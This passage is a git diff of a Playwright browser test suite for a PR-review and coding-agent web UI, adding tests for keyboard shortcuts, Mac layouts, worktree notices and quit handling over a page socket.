@@ -48,8 +48,9 @@ import { existsSync, readFileSync } from 'node:fs';
 import { server } from '../../server.js';
 import { bucket } from '../../files.js';
 import { rollup } from '../../github.js';
-import { firefoxEnv } from '../../tools/driver.mjs';
+import { firefoxEnv, pinPlatform } from '../../tools/driver.mjs';
 import { QUIT_CODE } from '../../public/ui.js';
+import { HINT_MS } from '../../public/keys.js';
 
 // If a socket ever gets past the mock, the in-process server spawns this (read
 // at connect time) rather than a real `claude` in this repo -- which is what the
@@ -218,7 +219,9 @@ const posted = [];
 // unless a test is about it, since the real one would ask this clone's git.
 // `pty` is the mock socket's handler, for a test that needs the agent to do
 // something. A regex, not `**/pty`: a glob has to match the whole URL, so the
-// exit bar's `/pty?model=...` slipped past it to the real server. `whoami` is
+// exit bar's `/pty?model=...` slipped past it to the real server. `pageSocket`
+// is the handler for the page's own socket (`/page`), which carries nothing
+// but a quit's close: mocked and left open unless a test is about it. `whoami` is
 // the model and effort prcoder's command line started the agent with, which
 // the exit bar is filled with -- or a function given the route, for a test
 // that answers it late. `folds` serves index.html with that list in place of
@@ -229,11 +232,19 @@ const posted = [];
 // `history` is /api/history's answer for a page with the History column -- or
 // a function answering the route, for a test that counts the reads -- and
 // null for one without: whoami then says there is none to read, so no column
-// is drawn and no last-prompt notice put up, which is what every other test
-// here expects of a first open.
-async function newPage({ prs = [], st = status, ready = '#pr-head .pr-title', below = null, pty = () => {},
-  whoami = { model: '', effort: '' }, folds = null, init = null, clock = false, history = null, worktrees = [] } = {}) {
+// is drawn, which is what every other test here expects of a first open.
+// `platform` is the navigator.platform the page reads, and it is Linux unless
+// a test is about a Mac, so a run on a Mac does what CI's does. Two things
+// hang on it. xterm on a Mac leaves Alt+key to the browser, which under
+// Playwright types nothing, so a test could not tell a key the agent got from
+// one it lost; on Linux it sends ESC m for Alt+M on the keydown. And
+// Playwright's Alt+key arrives as the key's own character, `m` or `]`, and
+// on a Mac `]` is Option typing an ASCII symbol, which bindKeys leaves to the
+// agent (pinPlatform in tools/driver.mjs).
+async function newPage({ prs = [], st = status, ready = '#pr-head .pr-title', below = null, pty = () => {}, pageSocket = () => {},
+  whoami = { model: '', effort: '' }, folds = null, init = null, clock = false, history = null, worktrees = [], platform = 'Linux x86_64' } = {}) {
   const p = await browser.newPage();
+  await p.addInitScript(pinPlatform, platform);
   if (init) await p.addInitScript(init);
   if (clock) await p.clock.install(clock === true ? undefined : { time: clock });
   if (folds) {
@@ -246,6 +257,7 @@ async function newPage({ prs = [], st = status, ready = '#pr-head .pr-title', be
     });
   }
   await p.routeWebSocket(/\/pty(\?|$)/, pty);
+  await p.routeWebSocket(/\/page$/, pageSocket);
   await p.route('**/api/whoami', (r) => (typeof whoami === 'function'
     ? whoami(r) : r.fulfill({ json: { started: whoami, version: '0.0.0-test', history: !!history } })));
   await p.route('**/api/history', (r) => (typeof history === 'function'
@@ -425,6 +437,194 @@ test('the queue\'s PR #N tab names each box by its line, and its ▶ types the l
   for (let i = 0; !typed.length && i < 100; i++) await new Promise((r) => setTimeout(r, 50));
   assert.deepEqual(typed, ['first task']);
   assert.equal(await box.isChecked(), false);
+  await fresh.close();
+});
+
+// Alt+[, ] and \ press the queue's Local, PRs and Issues tabs, from the page
+// and from the terminal alike, and the agent gets none of them: not ESC [,
+// which it would read as the start of a control sequence. The focus stays
+// where it was, so the prompt being typed is not left.
+test('Alt+[, Alt+] and Alt+\\ switch the queue\'s tab, from the terminal too', { skip }, async () => {
+  const { fresh, typed } = await agentPage();
+  const on = (name) => fresh.waitForSelector(`#queue-body .tab.on[data-tab="${name}"]`);
+  await fresh.locator('#queue-body .tab[data-tab="issues"]').waitFor();
+  await fresh.locator('#term-host').click();
+  await fresh.keyboard.press('Alt+BracketRight');
+  await on('pulls');
+  await fresh.keyboard.press('Alt+Backslash');
+  await on('issues');
+  await fresh.keyboard.press('Alt+BracketLeft');
+  await on('local');
+  assert.equal(await fresh.evaluate(() => !!document.activeElement?.closest('#term-host')), true, 'focus still in the terminal');
+  await settle(fresh);
+  assert.deepEqual(typed(), [], 'the agent got none of the three');
+  await fresh.locator('#term-host textarea').evaluate((t) => t.blur());
+  await fresh.keyboard.press('Alt+Backslash');
+  await on('issues');
+  await fresh.close();
+});
+
+// Holding Alt alone for a moment (HINT_MS), from the terminal as from
+// anywhere, puts each key on the control it presses; letting go puts them
+// away. A key pressed before the moment is up keeps them from showing at all,
+// as a Mac's Option typing or a known shortcut does. Ctrl+Alt is not Alt
+// alone: on Windows it is AltGr, typing a character.
+test('holding Alt shows each shortcut\'s key on the control it presses', { skip }, async () => {
+  const fresh = await newPage();
+  await fresh.locator('#queue-body .tab[data-tab="issues"]').waitFor();
+  const held = () => fresh.evaluate(() => document.documentElement.classList.contains('alt-held'));
+  // The key a control shows, or null: its data-hint while the ::after is
+  // drawn. Not the ::after's content, which Firefox reports as the attr()
+  // unresolved and Chromium with the backslash escaped. One evaluate, not
+  // $eval, since the queue redraws its tabs (test/CLAUDE.md).
+  const badge = (sel) => fresh.evaluate((s) => {
+    const el = document.querySelector(s);
+    return getComputedStyle(el, '::after').content === 'none' ? null : el.dataset.hint;
+  }, sel);
+  const past = () => fresh.waitForTimeout(HINT_MS + 200);
+  // Whether the last release of Alt was taken from the browser, which would
+  // otherwise give Firefox on Windows and Linux its menu bar, and the focus.
+  await fresh.evaluate(() => window.addEventListener('keyup', (e) => { if (e.key === 'Alt') window.altUpTaken = e.defaultPrevented; }));
+  const taken = () => fresh.evaluate(() => window.altUpTaken);
+  await fresh.locator('#term-host').click();
+  await fresh.keyboard.down('Alt');
+  assert.equal(await held(), false, 'not at once');
+  await fresh.waitForFunction(() => document.documentElement.classList.contains('alt-held'));
+  assert.equal(await badge('#queue-body .tab[data-tab="local"]'), '[');
+  assert.equal(await badge('#queue-body .tab[data-tab="pulls"]'), ']');
+  assert.equal(await badge('#queue-body .tab[data-tab="issues"]'), '\\');
+  assert.equal(await badge('#term-fold'), 'G');
+  assert.equal(await badge('#queue-body .tab[data-tab="done"]'), null, 'a tab with no key has no badge');
+  // Every badge inside the window, the PR switcher's included: its header is
+  // at the window's top, where the badge's usual raise would cut it off.
+  const outside = await fresh.evaluate(() => [...document.querySelectorAll('[data-hint]')]
+    .filter((el) => el.checkVisibility())
+    .filter((el) => {
+      const r = el.getBoundingClientRect();
+      const after = getComputedStyle(el, '::after');
+      return r.top + parseFloat(after.top) < 0 || r.right - parseFloat(after.right) > innerWidth;
+    })
+    .map((el) => el.dataset.hint));
+  assert.deepEqual(outside, [], 'a badge past the window\'s edge');
+  // Alt+] redraws the tab strip, and no repeat of Alt comes to redraw the
+  // badges: a Mac never repeats Option, and elsewhere the repeat moves to ].
+  await fresh.keyboard.press('BracketRight');
+  await fresh.waitForSelector('#queue-body .tab.on[data-tab="pulls"]');
+  assert.equal(await held(), true, 'still held through Alt+]');
+  assert.equal(await badge('#queue-body .tab[data-tab="local"]'), '[', 'a tab the redraw replaced keeps its badge');
+  assert.equal(await badge('#queue-body .tab[data-tab="issues"]'), '\\');
+  await fresh.keyboard.press('BracketLeft');
+  await fresh.waitForSelector('#queue-body .tab.on[data-tab="local"]');
+  await fresh.keyboard.up('Alt');
+  assert.equal(await held(), false);
+  assert.equal(await taken(), true, 'a release after the badges is not the menu bar\'s');
+  assert.equal(await badge('#queue-body .tab[data-tab="local"]'), null);
+  await fresh.keyboard.press('Alt');
+  assert.equal(await taken(), false, 'a quick tap of Alt is left to the browser');
+  await fresh.keyboard.down('Alt');
+  await fresh.keyboard.press('BracketRight');
+  await past();
+  assert.equal(await held(), false, 'a key inside the moment: no badges');
+  await fresh.keyboard.up('Alt');
+  await fresh.keyboard.down('Control');
+  await fresh.keyboard.down('Alt');
+  await past();
+  assert.equal(await held(), false, 'Ctrl+Alt is AltGr on Windows');
+  await fresh.keyboard.up('Alt');
+  await fresh.keyboard.up('Control');
+  await fresh.close();
+});
+
+// The same tab key twice in quick succession folds the diff and the coding
+// agent pane, the one way to fold both, so the queue has the column. One
+// press folds nothing, two different keys fold nothing, and the second press
+// does not click the tab again, which would reload it.
+//
+// The double press is Alt+\, a key not pressed before it, with the page's
+// clock held still across the two presses. Each press is a round trip to the
+// page, and two of them on a loaded CI runner can take longer than AGAIN_MS,
+// which would make the second press a first one. Alt+[ again would race the
+// other way: on a fast machine it lands within AGAIN_MS of the Alt+[ before
+// it, and one press folds.
+test('a queue tab\'s key pressed twice folds the diff and the coding agent pane', { skip }, async () => {
+  const { fresh, typed } = await agentPage();
+  const off = () => fresh.$eval('main', (m) => ['diff', 'term', 'queue'].filter((p) => m.classList.contains(`${p}-off`)));
+  await fresh.locator('#pr-head .tab', { hasText: 'Files' }).click();
+  await fresh.locator('.file[data-path="app.tsx"] .path').click();
+  await fresh.waitForSelector('#diff-body .dl');
+  await fresh.evaluate(() => {
+    window.tabClicks = 0;
+    document.querySelector('#queue-body').addEventListener('click', (e) => { if (e.target.closest('.tab')) window.tabClicks++; }, true);
+  });
+  await fresh.locator('#term-host').click();
+  await fresh.keyboard.press('Alt+BracketRight');
+  await fresh.keyboard.press('Alt+BracketLeft');
+  await fresh.waitForSelector('#queue-body .tab.on[data-tab="local"]');
+  assert.deepEqual(await off(), [], 'two different keys are two switches');
+  assert.equal(await fresh.evaluate(() => window.tabClicks), 2);
+  await fresh.evaluate(() => {
+    const now = performance.now();
+    performance.now = () => now;   // an own property, over Performance.prototype's
+  });
+  await fresh.keyboard.press('Alt+Backslash');
+  await fresh.keyboard.press('Alt+Backslash');
+  await fresh.evaluate(() => { delete performance.now; });
+  await fresh.waitForFunction(() => ['diff-off', 'term-off'].every((c) => document.querySelector('main').classList.contains(c)));
+  assert.deepEqual(await off(), ['diff', 'term']);
+  await fresh.waitForSelector('#queue-body .tab.on[data-tab="issues"]');
+  assert.equal(await fresh.evaluate(() => window.tabClicks), 3, 'the second press does not reload the tab');
+  assert.equal(await fresh.evaluate(() => document.activeElement?.id), 'term-fold', 'the focus is on the ▼ that brings the terminal back');
+  await settle(fresh);
+  assert.deepEqual(await off(), ['diff', 'term'], 'and nothing unfolds either one');
+  assert.deepEqual(typed(), [], 'the agent got none of it');
+  await fresh.keyboard.press('Alt+KeyG');
+  await fresh.waitForFunction(() => !document.querySelector('main').classList.contains('term-off'));
+  await fresh.close();
+});
+
+// A navigator.keyboard whose layout map says what each key types without
+// Option, as Chromium's does, for a test to choose the layout. bindKeys reads
+// it before the first press.
+const layoutMap = (keys) => `Object.defineProperty(Navigator.prototype, 'keyboard', { configurable: true,
+  get: () => ({ getLayoutMap: async () => new Map(${JSON.stringify(Object.entries(keys))}) }) });`;
+
+// On a Mac whose layout types [ and ] with Option, as an Italian or Spanish
+// one does, the terminal keeps them: Alt+] there is a bracket for the prompt,
+// not a tab switch. Playwright's Alt+] arrives as `]`, which is that press
+// on a page that reads a Mac's platform, and the key right of P types + alone
+// on an Italian Mac. From anywhere else on the page it still switches the tab.
+test('Alt+] that types ] on a Mac goes to the agent, and switches the tab only outside the terminal', { skip }, async () => {
+  const fresh = await newPage({ platform: 'MacIntel', init: layoutMap({ BracketRight: '+' }) });
+  const tab = () => fresh.locator('#queue-body .tab.on').getAttribute('data-tab');
+  await fresh.locator('#queue-body .tab[data-tab="issues"]').waitFor();
+  const before = await tab();
+  assert.notEqual(before, 'pulls');
+  await fresh.locator('#term-host').click();
+  await fresh.keyboard.press('Alt+BracketRight');
+  await settle(fresh);
+  assert.equal(await tab(), before, 'the terminal kept the key');
+  await fresh.locator('#term-host textarea').evaluate((t) => t.blur());
+  await fresh.keyboard.press('Alt+BracketRight');
+  await fresh.waitForSelector('#queue-body .tab.on[data-tab="pulls"]');
+  // A letter is still the shortcut's: Alt+G arrives as `g`, which a Serbian
+  // or Korean Mac types with Option, and from the terminal it folds the diff
+  // (typesSymbol in public/keys.js says why).
+  await openFile(fresh);
+  await fresh.locator('#term-host').click();
+  await fresh.keyboard.press('Alt+KeyG');
+  await fresh.waitForFunction(() => document.querySelector('main').classList.contains('diff-off'));
+  await fresh.close();
+});
+
+// Where the key types ] without Option too, as / does on a Greek Mac, Option
+// added nothing the agent needs, so the terminal's Alt+] switches the tab.
+test('Alt+] that types what ] types alone on a Mac switches the tab from the terminal', { skip }, async () => {
+  const fresh = await newPage({ platform: 'MacIntel', init: layoutMap({ BracketRight: ']' }) });
+  await fresh.locator('#queue-body .tab[data-tab="issues"]').waitFor();
+  assert.notEqual(await fresh.locator('#queue-body .tab.on').getAttribute('data-tab'), 'pulls');
+  await fresh.locator('#term-host').click();
+  await fresh.keyboard.press('Alt+BracketRight');
+  await fresh.waitForSelector('#queue-body .tab.on[data-tab="pulls"]');
   await fresh.close();
 });
 
@@ -819,7 +1019,7 @@ test('the milestone line is above the state: a yellow dot and No milestone on a 
 const WORKTREES = [
   { path: '/r/pipeline', name: 'pipeline', branch: 'main', main: true, here: false, prunable: false, url: null },
   { path: '/w/topic', name: 'topic', branch: 'topic', main: false, here: true, prunable: false, url: null },
-  { path: '/w/other', name: 'other', branch: 'other-work', main: false, here: false, prunable: false, url: 'http://localhost:10999' },
+  { path: '/w/other', name: 'other', branch: 'other-work', main: false, here: false, prunable: false, url: 'http://localhost:10999', tabs: 2 },
   { path: '/w/pr-7', name: 'pr-7', branch: null, main: false, here: false, prunable: false, url: null },
 ];
 // One whose directory was deleted without `git worktree remove`: still listed.
@@ -831,7 +1031,7 @@ const WT = '#pr-head .pr-worktree button.picker';
 // pick of another says where its prcoder is rather than moving this one.
 test('the worktree line is under the milestone, and a pick says where that working copy\'s prcoder is', { skip }, async () => {
   assert.equal(await page.locator('#pr-head .pr-worktree').count(), 0, 'one working copy: no line');
-  const p = await newPage({ worktrees: WORKTREES });
+  const p = await newPage({ worktrees: WORKTREES, init: stubClipboard });
   await p.waitForSelector(WT);
   const rows = await p.$$eval('#pr-head > *', (els) => els.map((e) => e.className));
   assert.deepEqual(rows.slice(rows.indexOf('pr-milestone untriaged')), ['pr-milestone untriaged', 'meta pr-worktree', 'meta pr-state', 'tabs']);
@@ -841,7 +1041,7 @@ test('the worktree line is under the milestone, and a pick says where that worki
   assert.match(await p.locator('#pr-head .pr-worktree a').getAttribute('href'), /\/docs\/Worktrees\.md$/);
   assert.deepEqual(await pickerRows(p, 'worktree'), ['pipeline (main working copy)', 'topic', 'other', 'pr-7']);
   assert.deepEqual(await p.locator(`${popOf('worktree')} .picker-detail`).allTextContents(),
-    ['main · no prcoder running', 'topic · here', 'other-work · prcoder running', 'detached HEAD · no prcoder running']);
+    ['main · no prcoder running', 'topic · here', 'other-work · prcoder running, 2 tabs open', 'detached HEAD · no prcoder running']);
   assert.equal(await p.locator(`${popOf('worktree')} [data-key="/w/topic"]`).getAttribute('aria-current'), 'true');
   // The one this prcoder is in is no pick.
   await pickRow(p, 'worktree', '/w/topic');
@@ -849,12 +1049,24 @@ test('the worktree line is under the milestone, and a pick says where that worki
   // One with a prcoder running: the link to it, and why it was not opened.
   const line = '#notices > li[data-kind="worktree"]';
   await pickRow(p, 'worktree', '/w/other');
-  assert.match(await p.locator(`${line} .text`).textContent(), /^other \(on other-work\) has a prcoder running\. .*a second tab starts a second coding agent there\./);
+  assert.match(await p.locator(`${line} .text`).textContent(), /^other \(on other-work\) has a prcoder running, with 2 tabs open\. A new tab starts a new coding agent there: /);
   assert.equal(await p.locator(`${line} a`).getAttribute('href'), 'http://localhost:10999');
   // One with none: the command that starts it, in place of the last notice.
   await pickRow(p, 'worktree', '/w/pr-7');
   assert.equal(await p.locator(line).count(), 1);
-  assert.match(await p.locator(`${line} .text`).textContent(), /^No prcoder is running in pr-7\. To start one, in a terminal: cd \/w\/pr-7 && prcoder/);
+  assert.match(await p.locator(`${line} .text`).textContent(), /^No prcoder is running in pr-7\. To start one, in a terminal: cd \/w\/pr-7 && prcoder$/);
+  // Its Copy puts the command on the clipboard, and takes the line away; one
+  // the browser refuses is offered again, with no word of a drag, and says the
+  // command, since the line that held it is gone.
+  await p.evaluate(() => { window.refuseClipboard = true; });
+  await p.locator(`${line} button.act`).click();
+  const refusal = p.locator('#notices > li[data-kind="clipboard"]');
+  assert.equal(await refusal.locator('.text').textContent(), 'The browser refused to copy `cd /w/pr-7 && prcoder`.');
+  assert.equal(await p.locator(line).count(), 0);
+  await p.evaluate(() => { window.refuseClipboard = false; });
+  await refusal.locator('button.act').click();
+  await refusal.waitFor({ state: 'detached' });
+  assert.deepEqual(await p.evaluate(() => window.copiedText), ['cd /w/pr-7 && prcoder']);
   assert.equal(await p.locator(`${WT} .picker-value`).textContent(), 'topic', 'still in the one it was started in');
   // Found by the branch as well as the directory's name.
   await openPicker(p, 'worktree');
@@ -863,13 +1075,24 @@ test('the worktree line is under the milestone, and a pick says where that worki
   await p.keyboard.press('Escape');
   await p.close();
 
+  // One with no tab open is likely forgotten: the row says so, and the link
+  // is the way back in rather than a second session.
+  const idle = await newPage({ worktrees: WORKTREES.map((w) => (w.name === 'other' ? { ...w, tabs: 0 } : w)) });
+  await idle.waitForSelector(WT);
+  await openPicker(idle, 'worktree');
+  assert.equal(await idle.locator(`${popOf('worktree')} [data-key="/w/other"] .picker-detail`).textContent(), 'other-work · prcoder running, no tab open');
+  await idle.keyboard.press('Escape');
+  await pickRow(idle, 'worktree', '/w/other');
+  assert.match(await idle.locator(`${line} .text`).textContent(), /^other \(on other-work\) has a prcoder running, with no tabs open\. A new tab starts a new coding agent there: /);
+  await idle.close();
+
   // One git still lists with its directory gone says so, and how to forget it.
   const q = await newPage({ worktrees: [...WORKTREES, GONE] });
   await q.waitForSelector(WT);
   await openPicker(q, 'worktree');
   assert.equal(await q.locator(`${popOf('worktree')} [data-key="/w/old"] .picker-detail`).textContent(), 'old-work · directory gone');
   await pickRow(q, 'worktree', '/w/old');
-  assert.match(await q.locator(`${line} .text`).textContent(), /^old \(on old-work\) is still listed by git, but its directory is gone: `git worktree prune` forgets it/);
+  assert.match(await q.locator(`${line} .text`).textContent(), /^old \(on old-work\) is still listed by git, but its directory is gone: `git worktree prune` forgets it\.$/);
   await q.close();
 });
 
@@ -2021,8 +2244,8 @@ test('Wrap folds a long line inside the pane, and stays pressed across a reload'
 
 // Safari's private mode throws on every write, and setPref says a refused
 // write holds for the session -- so Wrap has to toggle both ways, and Wrap and
-// a hidden outline stay as set from one file to the next, without storage ever
-// taking the choice.
+// the outline stay as set from one file to the next, shown or hidden, without
+// storage ever taking the choice.
 test('Wrap and the outline hold across files when storage refuses writes', { skip }, async () => {
   const fresh = await newPage({ st: withLong(status) });
   await fresh.addInitScript(() => {
@@ -2053,9 +2276,15 @@ test('Wrap and the outline hold across files when storage refuses writes', { ski
   await fresh.keyboard.press('Alt+KeyW');
   assert.equal(await pressed(), 'true', 'and Alt+W flips it too');
 
-  // The outline is stored the same way, and a hidden one must stay hidden.
+  // The outline is stored the same way: shown, it must stay shown, and hidden
+  // again it must stay hidden.
   const hidden = () => fresh.$eval('#diff', (el) => el.classList.contains('outline-off'));
+  assert.equal(await hidden(), true, 'closed until asked for');
+  await fresh.click('#diff-outline-show');
   await fresh.waitForSelector('#diff-outline button');
+  await open('long.txt');
+  await open('evil.js');
+  assert.equal(await hidden(), false, 'shown, it stays shown on the next file');
   await fresh.click('#diff-outline-hide');
   assert.equal(await hidden(), true, 'the outline hides');
   await open('long.txt');
@@ -2189,7 +2418,7 @@ test('Alt+/ shows every shortcut, from the terminal too, and Escape puts the foc
   await fresh.locator('#term-host').click();
   await fresh.keyboard.press('Alt+Slash');
   await fresh.waitForFunction(() => document.getElementById('keys').open);
-  // agentPage is on Linux (onLinux, below), so the sheet spells Alt+V as the
+  // newPage is on Linux, so the sheet spells Alt+V as the
   // table does, on a Mac too; keyLabel's ⌥V is the unit test's.
   const documented = readFileSync(new URL('../../docs/Panes.md', import.meta.url), 'utf8')
     .split('\n').map((l) => l.match(/^\| (Alt\+\S+) /)?.[1]).filter(Boolean);
@@ -2197,6 +2426,7 @@ test('Alt+/ shows every shortcut, from the terminal too, and Escape puts the foc
   assert.deepEqual(await fresh.$$eval('#keys-list kbd', (els) => els.map((el) => el.textContent)), documented);
   assert.match(await fresh.textContent('#keys-note'), /from the coding agent's terminal too/);
   assert.match(await fresh.textContent('#keys-note'), /as on a US keyboard/, 'a binding is a place, not a character');
+  assert.match(await fresh.textContent('#keys-note'), /Hold Alt to see the keys/);
   await fresh.keyboard.press('Escape');
   await fresh.waitForFunction(() => !document.getElementById('keys').open);
   assert.equal(await fresh.evaluate(() => !!document.activeElement?.closest('#term-host')), true, 'focus back in the terminal');
@@ -2209,10 +2439,10 @@ test('Alt+/ shows every shortcut, from the terminal too, and Escape puts the foc
   // The page behind a modal is inert, and so are its keys: a key tried out
   // while reading the sheet does nothing to the panes behind it.
   const before = await openPath(fresh);
-  for (const key of ['Alt+KeyJ', 'Alt+KeyX', 'Alt+KeyG']) await fresh.keyboard.press(key);
+  for (const key of ['Alt+KeyJ', 'Alt+KeyX', 'Alt+Equal', 'Alt+KeyG']) await fresh.keyboard.press(key);
   await settle(fresh);
   assert.equal(await openPath(fresh), before, 'no file opened behind the sheet');
-  assert.equal(await fresh.$eval('main', (el) => el.classList.contains('term-off')), false, 'nor the agent pane folded');
+  assert.equal(await focusIn(fresh, '#keys'), true, 'nor the focus sent after the terminal');
   await fresh.keyboard.press('Alt+Slash');
   assert.equal(await shown(), false, 'pressed again, it closes');
   await fresh.close();
@@ -2304,11 +2534,12 @@ test('a socket closed with prcoder\'s quit code gets the modal, and any other cl
   await gone.close();
 });
 
-// QUIT_CODE goes down a socket, so a tab whose agent had already exited when
-// prcoder went -- exit bar up, socket closed -- was never told, and went on
+// A tab whose agent had already exited -- exit bar up, the agent's socket
+// closed -- is told of a quit down its own /page socket. Here prcoder sent no
+// code, as one that crashed or was killed does not, and the tab went on
 // offering a Start that reached nothing. Its poll finds out instead: a fetch
-// that gets no answer, with the socket closed, is prcoder gone. With the
-// socket open a failed poll is only that, since the socket would say.
+// that gets no answer, with the agent's socket closed, is prcoder gone. With
+// that socket open a failed poll is only that, since the socket would say.
 test('a tab whose agent had already exited finds prcoder gone from its next poll', { skip }, async () => {
   let sock;
   const p = await newPage({ clock: true, pty: (ws) => { sock = ws; } });
@@ -2324,6 +2555,23 @@ test('a tab whose agent had already exited finds prcoder gone from its next poll
   await sock.close();
   await p.locator('#term-exit').waitFor({ state: 'visible' });
   await poll();
+  await p.waitForSelector('#dead:modal');
+  assert.equal(await p.isHidden('#term-exit'), true, 'no Start for a prcoder that is not there');
+  await p.close();
+});
+
+// A quit while the exit bar is up: the agent's socket is long closed, so the
+// quit's QUIT_CODE comes down the page's own, and the page locks at once,
+// without waiting for a poll. The server counts that socket as the tab, so
+// `prcoder cleanup` does not call a page at the exit bar one nobody has open.
+test('a quit while the exit bar is up locks the page from its own socket', { skip }, async () => {
+  let sock;
+  let own;
+  const p = await newPage({ pty: (ws) => { sock = ws; }, pageSocket: (ws) => { own = ws; } });
+  await sock.close();
+  await p.locator('#term-exit').waitFor({ state: 'visible' });
+  assert.equal(await p.locator('#dead:modal').count(), 0, 'only the agent went');
+  await own.close({ code: QUIT_CODE, reason: 'prcoder quit' });
   await p.waitForSelector('#dead:modal');
   assert.equal(await p.isHidden('#term-exit'), true, 'no Start for a prcoder that is not there');
   await p.close();
@@ -2639,8 +2887,8 @@ test('a toast keeps its message\'s line breaks', { skip }, async () => {
 });
 
 // A notice that waits is a line in the list over the right-hand panes, not a
-// toast: any number at once, one per kind, each gone on its box or its ✕, and
-// the panes below it moved down rather than covered.
+// toast: any number at once, the newest first, one per kind, each gone on its
+// box or its ✕, and the panes below it moved down rather than covered.
 test('notices that wait are lines over the right-hand panes, one per kind, dismissed by the box or the ✕', { skip }, async () => {
   const fresh = await newPage();
   const lines = () => fresh.locator('#notices > li .text').allTextContents();
@@ -2654,7 +2902,8 @@ test('notices that wait are lines over the right-hand panes, one per kind, dismi
     notice('first again', { kind: 'a' });
     toast('a toast does not take a line down');
   });
-  assert.deepEqual(await lines(), ['second a link', 'first again']);
+  assert.deepEqual(await lines(), ['first again', 'second a link']);
+  assert.deepEqual(await fresh.locator('#notices > li').allTextContents(), ['first again✕', 'second a link✕'], 'and nothing else on a line');
   assert.equal(await fresh.getAttribute('#notices a', 'href'), 'https://example.com/x');
   const list = await fresh.$eval('#notices', (el) => el.getBoundingClientRect());
   assert.equal(await top(), before + list.height, 'the terminal starts under the list');
@@ -2675,6 +2924,26 @@ test('notices that wait are lines over the right-hand panes, one per kind, dismi
   await fresh.close();
 });
 
+// The list is capped at about four lines and scrolls, so a new line has to
+// arrive where the list is being looked at: at the top, scrolled to.
+test('a new notice is in view at the top of a list that has been scrolled', { skip }, async () => {
+  const fresh = await newPage();
+  const list = await fresh.evaluate(async () => {
+    const { notice } = await import('/ui.js');
+    for (let i = 1; i <= 8; i++) notice(`notice ${i}`);
+    const el = document.getElementById('notices');
+    el.scrollTop = el.scrollHeight;
+    const scrolled = el.scrollTop;
+    notice('the newest');
+    const box = el.getBoundingClientRect();
+    const row = [...el.children].find((l) => l.textContent.includes('the newest')).getBoundingClientRect();
+    return { scrolled, seen: row.top >= box.top && row.bottom <= box.bottom };
+  });
+  assert.ok(list.scrolled > 0, 'the list was long enough to scroll');
+  assert.equal(list.seen, true);
+  await fresh.close();
+});
+
 // Dismissed from the keyboard, a line hands the focus on rather than dropping
 // it to <body>: to the same control on the next line, and with none left, to
 // the terminal.
@@ -2692,10 +2961,10 @@ test('dismissing a notice from the keyboard keeps the focus in the list, then gi
     if (line) return `${a.tagName.toLowerCase()} on ${line.querySelector('.text').textContent}`;
     return a.classList.contains('xterm-helper-textarea') ? 'terminal' : a.tagName.toLowerCase();
   });
-  await fresh.locator('#notices > li', { hasText: 'one' }).locator('button').focus();
+  await fresh.locator('#notices > li', { hasText: 'three' }).locator('button').focus();
   await fresh.keyboard.press('Enter');
   assert.equal(await focus(), 'button on two', 'the next line\'s ✕');
-  await fresh.locator('#notices > li', { hasText: 'three' }).locator('input').focus();
+  await fresh.locator('#notices > li', { hasText: 'one' }).locator('input').focus();
   await fresh.keyboard.press('Space');
   assert.equal(await focus(), 'input on two', 'the last line goes back to the one before');
   await fresh.keyboard.press('Space');
@@ -2723,11 +2992,11 @@ test('dismissing the last notice with the terminal folded gives the focus to its
 test('a notice that replaces one of its kind keeps the focus on the same control', { skip }, async () => {
   const fresh = await newPage();
   const say = (msg, kind) => fresh.evaluate(async ([msg, kind]) => { (await import('/ui.js')).notice(msg, { kind }); }, [msg, kind]);
-  await say('other', 'other');
   await say('switched to a', 'switched');
+  await say('other', 'other');
   await fresh.locator('#notices > li[data-kind="switched"] button').focus();
   await say('switched to b', 'switched');
-  assert.deepEqual(await fresh.$$eval('#notices > li .text', (ts) => ts.map((t) => t.textContent)), ['other', 'switched to b']);
+  assert.deepEqual(await fresh.$$eval('#notices > li .text', (ts) => ts.map((t) => t.textContent)), ['switched to b', 'other'], 'and goes to the top, as the newest');
   assert.equal(await fresh.evaluate(() => {
     const a = document.activeElement;
     return `${a.tagName.toLowerCase()} on ${a.closest('#notices > li')?.dataset.kind}`;
@@ -2798,15 +3067,12 @@ test('the History button is hidden when there is no history to read', { skip }, 
   await p.close();
 });
 
-// The History column and the last-prompt notice, from a listing the route
-// answers: the notice first, since it is up as soon as the agent connects,
-// sticky and text only; Enter in the terminal takes it down.
-// Then the column, minimised here as a page that last left it so opens: the
-// last stage on the header's ↺, and one click to open it beside Local -- the
-// days by the local calendar, the titled session and the worktree's, the
-// slash command marked, every row with its time and a copy button named by
-// words, and the search narrowing the rows.
-test('the History column lists what was sent by day and session, and the last prompt is a notice', { skip }, async () => {
+// The History column, from a listing the route answers, minimised as a page
+// that last left it so opens: the last stage on the header's ↺, and one click
+// to open it beside Local -- the days by the local calendar, the titled
+// session and the worktree's, the slash command marked, every row with its
+// time and a copy button named by words, and the search narrowing the rows.
+test('the History column lists what was sent by day and session', { skip }, async () => {
   const S = '6f1a2b3c-4d5e-4f60-8a9b-0c1d2e3f4a5b';
   const T = 'a1b2c3d4-e5f6-4a7b-8c9d-0e1f2a3b4c5d';
   // Fixed local times, so the day labels and the clock are the same at any
@@ -2853,29 +3119,25 @@ test('the History column lists what was sent by day and session, and the last pr
     return r.fulfill({ json: queue });
   });
   const toggle = p.locator('#queue-history-toggle');
-  const line = '#notices > li[data-kind="last-prompt"]';
-  await p.waitForSelector(line);
-  assert.match(await p.textContent(`${line} .text`), /^Last prompt, .+ \(Today 00:05\): \/code-review high$/);
-  // Text only: its one button is the list's ✕, not a ▶.
-  assert.equal(await p.locator(`${line} button`).count(), 1);
-  // The file is read when the page opens, so the last stage is on the ↺ with
-  // the column minimised, and the notice is drawn from the same read -- one,
-  // whole, with no `limit` of its own. Enter in the terminal is the next
-  // prompt, which takes the notice down and, a second later, has the file
-  // read again with the column still minimised, so the stage keeps up.
+  // The file is read when the page opens, once and whole, so the last stage is
+  // on the ↺ with the column minimised. Enter in the terminal is the next
+  // prompt, which a second later has the file read again with the column still
+  // minimised, so the stage keeps up.
   await p.waitForFunction(() => /^↺ \/code-review /.test(document.querySelector('#queue-history-toggle')?.textContent ?? ''));
   // The ↺ says the last stage: the newest command sent from the working copy
   // itself, how long ago, and nothing after it here; the hover has it in words.
   assert.match(await toggle.textContent(), /^↺ \/code-review (now|\d+[mh])$/);
   assert.match(await toggle.getAttribute('title'), /^show what you sent the coding agent \(Alt\+H\)\n\/code-review high, .+ \(Today 00:05\)$/);
-  assert.deepEqual(reads, [{}], 'one read on opening, for the stage and the notice both');
+  assert.deepEqual(reads, [{}], 'one read on opening');
+  // Set as the socket opens: an Enter before that goes nowhere.
+  await p.waitForFunction(() => sessionStorage.getItem('prcoder:pty'));
